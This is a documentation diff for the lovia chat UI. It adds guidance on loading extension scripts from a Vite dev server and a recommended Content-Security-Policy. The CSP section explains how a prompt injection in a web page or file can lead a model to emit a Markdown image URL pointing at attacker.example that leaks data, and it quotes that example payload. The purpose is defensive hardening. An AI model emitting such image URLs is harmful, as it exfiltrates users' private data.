@@ -731,6 +731,61 @@ lovia.registerView('dashboard', {
 [`examples/33_web_extensions.py`](../../examples/33_web_extensions.py) draws
 its docs view this way.
 
+#### With a bundler
+
+An entry in `ChatUI(scripts=[...])` may be a URL, so in development it can
+point at a Vite dev server and in production at the built file:
+
+```python
+def ui(dev_server: str | None) -> ChatUI:
+    if dev_server:  # Vite serves the source with HMR and injects the CSS
+        return ChatUI(assets="ui", scripts=[f"{dev_server}/src/dev.ts"])
+    return ChatUI(assets="ui", scripts=["dist/app.js"], styles=["dist/app.css"])
+```
+
+The lovia page is the host, not Vite's `index.html`, which changes three
+things in the Vite config and adds one file:
+
+```ts
+// vite.config.ts
+export default defineConfig(({ command }) => ({
+  plugins: [react()],
+  // Library mode leaves process.env.NODE_ENV for a consumer to replace;
+  // here the browser is the consumer.
+  define:
+    command === 'build' ? { 'process.env.NODE_ENV': JSON.stringify('production') } : {},
+  // No index.html to crawl: name the entry, or the first request fails
+  // (504 Outdated Optimize Dep) while Vite re-bundles the dependencies.
+  optimizeDeps: { entries: ['src/dev.ts'] },
+  // Asset URLs must point back at Vite, not at the lovia page's origin.
+  server: { port: 5173, strictPort: true, origin: 'http://localhost:5173' },
+  build: {
+    outDir: '../ui/dist',
+    lib: { entry: 'src/main.tsx', formats: ['es'], fileName: () => 'app.js', cssFileName: 'app' },
+  },
+}));
+```
+
+```ts
+// src/dev.ts: the dev entry. Vite's index.html would install React
+// Refresh's preamble; here it must come before any component module.
+import '@vitejs/plugin-react/preamble';
+import './main';
+```
+
+- `vite build` emits one ES module (plus its CSS), which the page imports
+  like any other script; `src/main.tsx` registers the views.
+- The page imports the dev entry from another origin (`localhost:5173`).
+  Vite's default `server.cors` allows pages on `localhost` and `127.0.0.1`;
+  serve the lovia page from another host and you must list it there.
+- A script still loading after 5 seconds stops holding up the page's start
+  (see [Extension scripts](#extension-scripts)), so a slow first dev load
+  registers its views late.
+
+[lovia-react](https://github.com/cymoo/lovia-react) is the worked example:
+React views styled with Tailwind and shadcn/ui, and a `--dev` flag that loads
+them from Vite.
+
 ## UI components
 
 A tool result can render as UI — a sortable table, a KPI strip — instead of
@@ -1448,9 +1503,65 @@ offers `/goal` for any agent that carries it (`AgentInfo.goal`).
   their own guard: an opaque origin that can't navigate itself away. A policy
   of your own (set at your proxy or in middleware) is inherited by those
   `srcdoc` frames, and the page relies on inline scripts, so its `script-src`
-  must allow them; `frame-src` doesn't affect `srcdoc` frames.
+  must allow them; `frame-src` doesn't affect `srcdoc` frames. A starting
+  policy is below.
 
 See the complete [Deployment](deployment.md) guide before production use.
+
+### A Content-Security-Policy
+
+The page renders the model's Markdown, and an image there whose address
+points at another host is fetched as soon as the reply shows. A model that
+read something it shouldn't pass on (a prompt injection in a web page or a
+file can ask it to) can put that data in the URL —
+`![](https://attacker.example/?d=...)` — and the browser sends it. Links
+still need a click; images don't.
+
+The smallest policy that stops this limits where images load from. Put it in
+the `head` block:
+
+```html+jinja
+{% block head %}
+<meta http-equiv="Content-Security-Policy" content="img-src 'self' data: blob:">
+{% endblock %}
+```
+
+`data:` is needed: the chart export and the stylesheet's icons use it.
+lovia's own code shows no `blob:` image today; keeping `blob:` lets an
+extension preview a file it holds. The `srcdoc` frames inherit the policy:
+an `html` page already allows only `data:` and `blob:` images, but check the
+Files panel's HTML preview if your users rely on it, since a previewed page's
+images now pass this rule as well.
+
+A stricter policy (a `default-src`, set in the same tag or as a header by
+your proxy) must keep allowing what the page and its frames use:
+
+```text
+default-src 'self';
+script-src 'self' 'unsafe-inline';
+style-src 'self' 'unsafe-inline';
+img-src 'self' data: blob:;
+font-src 'self' data:;
+media-src 'self' data: blob:;
+connect-src 'self';
+object-src 'self'
+```
+
+- `'unsafe-inline'` scripts: the theme script at the top of the page, the
+  relay script in the frame around each untrusted document, and the `html`
+  pages' own scripts. Styles: those frames' `<style>` elements.
+- `connect-src 'self'`: the API calls and the `/api/events` stream.
+- `object-src 'self'`: the PDF preview is an `<embed>`.
+- `font-src data:` and `media-src data: blob:`: what an `html` page's own
+  policy allows; leave them out and such a page loses them.
+- Mermaid and ECharts load from the app's `/static/` on first use, so
+  `'self'` covers them. No `'unsafe-eval'` is needed.
+- Add the origins your `ChatUI(scripts=, styles=)` and blocks load from.
+- `frame-src` doesn't affect the `srcdoc` frames; set it for your own
+  iframes.
+
+Check the browser console for CSP errors after adding one: an extension or
+view of yours may need more than this list.
 
 ## See also
 
